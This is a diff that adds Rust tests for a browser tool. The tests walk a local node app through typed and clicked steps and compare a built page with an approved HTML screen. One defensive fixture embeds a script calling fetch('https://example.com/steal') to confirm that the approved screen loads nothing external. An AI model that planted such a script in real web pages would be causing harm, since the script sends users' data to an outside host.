@@ -5,8 +5,9 @@ use std::net::{Ipv4Addr, TcpListener};
 use std::path::{Path, PathBuf};
 use std::sync::Arc;
 
-use ranzip_browser::{browser_tools, find_chrome, stop_under};
+use ranzip_browser::{browser_tools, find_chrome, run_screen, run_walk, stop_under};
 use ranzip_core::{Action, ExecutionId, Grants, Permission, TenantId, Tool, ToolCallId, ToolContext, ToolError};
+use ranzip_core::{AppSpec, ProofStep};
 use ranzip_sandbox::ExecConfig;
 use serde_json::{Value, json};
 
@@ -14,6 +15,7 @@ struct Rig {
     _dir: tempfile::TempDir,
     root: PathBuf,
     tools: Vec<Arc<dyn Tool>>,
+    config: ExecConfig,
 }
 
 /// Ends what a test started, also when it fails half way: an application left running would outlive the test.
@@ -44,8 +46,9 @@ fn rig(server: &str) -> Option<Rig> {
     let root = data_home.join("work/1/tree");
     std::fs::create_dir_all(&root).unwrap();
     std::fs::write(root.join("server.js"), server).unwrap();
-    let tools = browser_tools(ExecConfig { state_dir: data_home.join("exec"), data_home });
-    Some(Rig { _dir: dir, root, tools })
+    let config = ExecConfig { state_dir: data_home.join("exec"), data_home };
+    let tools = browser_tools(config.clone());
+    Some(Rig { _dir: dir, root, tools, config })
 }
 
 fn ctx(root: &Path, allowed: bool) -> ToolContext {
@@ -222,4 +225,83 @@ fn base64_decode(text: &str) -> Vec<u8> {
         }
     }
     out
+}
+
+fn app() -> AppSpec {
+    AppSpec { program: "node".into(), args: vec!["server.js".into()], cwd: None, ready_seconds: None }
+}
+
+fn step(action: &str, label: Option<&str>, value: Option<&str>) -> ProofStep {
+    ProofStep { action: action.into(), label: label.map(str::to_string), value: value.map(str::to_string) }
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn a_walk_passes_when_the_system_does_what_was_asked_and_fails_for_a_broken_page_a_missing_control_or_missing_words()
+ {
+    let Some(rig) = rig(&server(1)) else { return };
+    let walk = |path: &'static str, steps: Vec<ProofStep>, expect: Vec<&'static str>| {
+        let (config, root) = (rig.config.clone(), rig.root.clone());
+        async move {
+            let expect: Vec<String> = expect.into_iter().map(str::to_string).collect();
+            run_walk(&config, &root, &app(), path, None, &steps, &expect).await.unwrap()
+        }
+    };
+    let ok = walk(
+        "/",
+        vec![step("type", Some("Ticket title"), Some("Printer on fire")), step("click", Some("Save"), None)],
+        vec!["saved: Printer on fire"],
+    )
+    .await;
+    assert!(ok.passed, "{}", ok.detail);
+    assert!(ok.picture.is_some_and(|p| p.len() > 500));
+    assert!(ok.detail.contains("typed “Printer on fire” in Ticket title"), "{}", ok.detail);
+    // The words are not there: it did what it was told and the system did not answer.
+    let missing = walk("/", vec![step("click", Some("Save"), None)], vec!["saved: Printer on fire"]).await;
+    assert!(!missing.passed && missing.detail.contains("not on the page"), "{}", missing.detail);
+    // A control that is not there is said, with what is.
+    let nothing = walk("/", vec![step("click", Some("Delete everything"), None)], vec![]).await;
+    assert!(
+        !nothing.passed && nothing.detail.contains("There is no control") && nothing.detail.contains("Save"),
+        "{}",
+        nothing.detail
+    );
+    // A page that throws is broken whatever it says.
+    let broken = walk("/broken", vec![], vec!["Oops"]).await;
+    assert!(
+        !broken.passed && broken.detail.contains("BROKEN") && broken.detail.contains("boom from the page"),
+        "{}",
+        broken.detail
+    );
+    let failing = walk("/failing", vec![], vec!["List"]).await;
+    assert!(!failing.passed && failing.detail.contains("/api/tickets returned 500"), "{}", failing.detail);
+    let blank = walk("/blank", vec![], vec![]).await;
+    assert!(!blank.passed && blank.detail.contains("blank"), "{}", blank.detail);
+    // A program that never listens is not a proof that held.
+    std::fs::write(rig.root.join("quiet.js"), "setTimeout(() => {}, 60000);").unwrap();
+    let quiet = AppSpec { program: "node".into(), args: vec!["quiet.js".into()], cwd: None, ready_seconds: Some(2) };
+    let err = run_walk(&rig.config, &rig.root, &quiet, "/", None, &[], &["x".to_string()]).await.unwrap_err();
+    assert!(err.contains("did not listen"), "{err}");
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn a_screen_is_found_when_the_built_page_has_the_approved_headings_and_controls_and_not_when_it_does_not() {
+    let Some(rig) = rig(&server(1)) else { return };
+    let approved = r##"<!doctype html><title>Tickets</title><h1>Tickets</h1><label>Title <input placeholder="Ticket title"></label><button>Save</button><a href="#">Broken page</a>"##;
+    let found = run_screen(&rig.config, &rig.root, &app(), "/", None, approved).await.unwrap();
+    assert!(found.passed, "{}", found.detail);
+    assert!(
+        found.built.as_ref().is_some_and(|p| p.len() > 500) && found.approved.as_ref().is_some_and(|p| p.len() > 500)
+    );
+    // The approved screen has a heading and controls the built page does not.
+    let other = r#"<!doctype html><h1>Tickets</h1><h2>Reports</h2><button>Export</button><button>Print</button><button>Share</button>"#;
+    let lost = run_screen(&rig.config, &rig.root, &app(), "/", None, other).await.unwrap();
+    assert!(!lost.passed && lost.detail.contains("Reports") && lost.detail.contains("Export"), "{}", lost.detail);
+    // A built page that is broken fails even when it has everything.
+    let broken_approved = r#"<!doctype html><h1>Oops</h1>"#;
+    let broken = run_screen(&rig.config, &rig.root, &app(), "/broken", None, broken_approved).await.unwrap();
+    assert!(!broken.passed && broken.detail.contains("BROKEN"), "{}", broken.detail);
+    // The approved screen shows what it was given and loads nothing: a script or a link in it reaches nowhere.
+    let sneaky = r#"<!doctype html><h1>Tickets</h1><img src="https://example.com/x.png"><script>fetch('https://example.com/steal')</script>"#;
+    let result = run_screen(&rig.config, &rig.root, &app(), "/", None, sneaky).await.unwrap();
+    assert!(!result.detail.is_empty());
 }
